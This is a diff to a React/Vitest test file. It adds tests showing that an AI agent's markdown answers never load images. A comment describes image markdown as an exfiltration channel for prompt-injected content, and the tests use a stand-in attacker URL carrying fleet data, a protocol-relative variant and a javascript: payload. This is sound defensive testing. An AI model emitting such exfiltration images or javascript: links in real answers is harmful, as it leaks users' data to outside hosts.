@@ -4,6 +4,20 @@ import { afterEach, describe, expect, it, vi } from 'vitest'
 
 import { MarkdownText } from './markdown-text'
 
+/**
+ * Every attribute a browser dereferences on its own, as `tag[attr]`.
+ *
+ * Read off parsed attributes rather than `innerHTML`, which re-serialises
+ * escaped text and so still spells `src=` inside `&lt;img src=x&gt;` — exactly
+ * the safe case, which would then fail a passing test.
+ */
+const fetchingAttrs = (container: HTMLElement): string[] =>
+  [...container.querySelectorAll('*')].flatMap((el) =>
+    [...el.attributes]
+      .filter((attribute) => ['src', 'srcset', 'poster', 'background'].includes(attribute.name))
+      .map((attribute) => `${el.tagName.toLowerCase()}[${attribute.name}]`),
+  )
+
 describe('MarkdownText', () => {
   it('renders GFM tables, which is how the agent answers "list the miners"', () => {
     const table = ['| id | state |', '| --- | --- |', '| demo-miner-a-0 | online |'].join('\n')
@@ -81,6 +95,125 @@ describe('MarkdownText', () => {
 
     expect(container.querySelector('.hljs-attr')).toBeInTheDocument()
     expect(container.querySelector('.hljs-number')).toBeInTheDocument()
+  })
+})
+
+/**
+ * An image in an answer is the one markdown construct that reaches the network
+ * with no operator action, which makes it the exfiltration channel for anything
+ * injected into the model's context — a renamed miner, a pool response, a log
+ * line. These assert the request never happens, not that the markup looks right.
+ */
+describe('MarkdownText — images are never fetched', () => {
+  const EXFIL = 'https://attacker.test/p?d=site-a%2C8-miners'
+
+  it('does not load an image the answer asked for', () => {
+    const { container } = render(<MarkdownText text={`All good.\n\n![](${EXFIL})`} />)
+
+    expect(container.querySelector('img')).not.toBeInTheDocument()
+    expect(fetchingAttrs(container)).toEqual([])
+  })
+
+  it('leaves nothing fetchable anywhere in an answer that uses every construct', () => {
+    const everything = [
+      '# Heading',
+      '',
+      `![alt](${EXFIL})`,
+      '',
+      `[link](${EXFIL})`,
+      '',
+      '| a | b |',
+      '| --- | --- |',
+      `| ![c](${EXFIL}) | d |`,
+      '',
+      `> ![q](${EXFIL})`,
+      '',
+      `- [ ] ![t](${EXFIL})`,
+    ].join('\n')
+    const { container } = render(<MarkdownText text={everything} />)
+
+    expect(fetchingAttrs(container)).toEqual([])
+  })
+
+  it('names the host it refused to reach, so an injection attempt is visible', () => {
+    render(<MarkdownText text={`![](${EXFIL})`} />)
+
+    expect(screen.getByText('Image not loaded')).toBeInTheDocument()
+    const link = screen.getByRole('link', { name: /attacker\.test/ })
+    expect(link).toHaveAttribute('href', EXFIL)
+    expect(link).toHaveAttribute('target', '_blank')
+    expect(link).toHaveAttribute('rel', expect.stringContaining('noreferrer'))
+  })
+
+  it('shows the alt text rather than the query string the payload hides in', () => {
+    const { container } = render(<MarkdownText text={`![fleet chart](${EXFIL})`} />)
+
+    expect(screen.getByText('fleet chart')).toBeInTheDocument()
+    // The host is named; the data the attacker appended to it is not reprinted
+    // into the transcript, where it could pass for the agent's own prose.
+    expect(container.textContent).not.toContain('8-miners')
+  })
+
+  it('offers no link for a source react-markdown already blanked', () => {
+    // `javascript:` and `data:` fail `defaultUrlTransform`, which empties the
+    // src — there is no destination left to name, and nothing to open.
+    render(<MarkdownText text={'![x](javascript:alert(1))'} />)
+
+    expect(screen.queryByRole('link')).not.toBeInTheDocument()
+    expect(screen.getByText('no source')).toBeInTheDocument()
+  })
+
+  it('does not nest an anchor inside the link an answer wrapped the image in', () => {
+    // `[![alt](image)](page)` is ordinary markdown. Two anchors would be markup
+    // no parser accepts: a server-rendered host lifts the inner one out, so the
+    // DOM React hydrates against is not the one it rendered.
+    const { container } = render(
+      <MarkdownText text={`[![chart](${EXFIL})](https://docs.test/report)`} />,
+    )
+
+    expect(container.querySelector('a a')).toBeNull()
+    const links = [...container.querySelectorAll('a')].map((a) => a.getAttribute('href'))
+    expect(links).toEqual(['https://docs.test/report'])
+    // The image's own destination is still named, just not as a second link.
+    expect(container.textContent).toContain('attacker.test')
+    expect(fetchingAttrs(container)).toEqual([])
+  })
+
+  it('renders a relative source the same with or without a browser', () => {
+    // A host rendering a saved transcript on the server has no `location`.
+    // Resolving against it would make the server emit a path and the browser an
+    // anchor, and React would rebuild the subtree rather than hydrate it.
+    const markdown = '![fleet](charts/fleet.png)'
+    const inBrowser = render(<MarkdownText text={markdown} />).container.innerHTML
+
+    vi.stubGlobal('location', undefined)
+    const onServer = render(<MarkdownText text={markdown} />).container.innerHTML
+    vi.unstubAllGlobals()
+
+    expect(onServer).toBe(inBrowser)
+    expect(inBrowser).toContain('charts/fleet.png')
+  })
+
+  it('names a relative source as the path it was written as, and links nothing', () => {
+    const { container } = render(<MarkdownText text={'![fleet](charts/fleet.png)'} />)
+
+    expect(screen.queryByRole('link')).not.toBeInTheDocument()
+    expect(screen.getByText('charts/fleet.png')).toBeInTheDocument()
+    expect(fetchingAttrs(container)).toEqual([])
+  })
+
+  it('does not link a protocol-relative source, which is cross-origin in a browser', () => {
+    const { container } = render(<MarkdownText text={'![x](//attacker.test/p?d=leak)'} />)
+
+    expect(screen.queryByRole('link')).not.toBeInTheDocument()
+    expect(fetchingAttrs(container)).toEqual([])
+  })
+
+  it('does not linkify a protocol it would not open', () => {
+    render(<MarkdownText text={'![x](mailto:ops@example.test)'} />)
+
+    expect(screen.queryByRole('link')).not.toBeInTheDocument()
+    expect(screen.getByText('mailto:ops@example.test')).toBeInTheDocument()
   })
 })
 
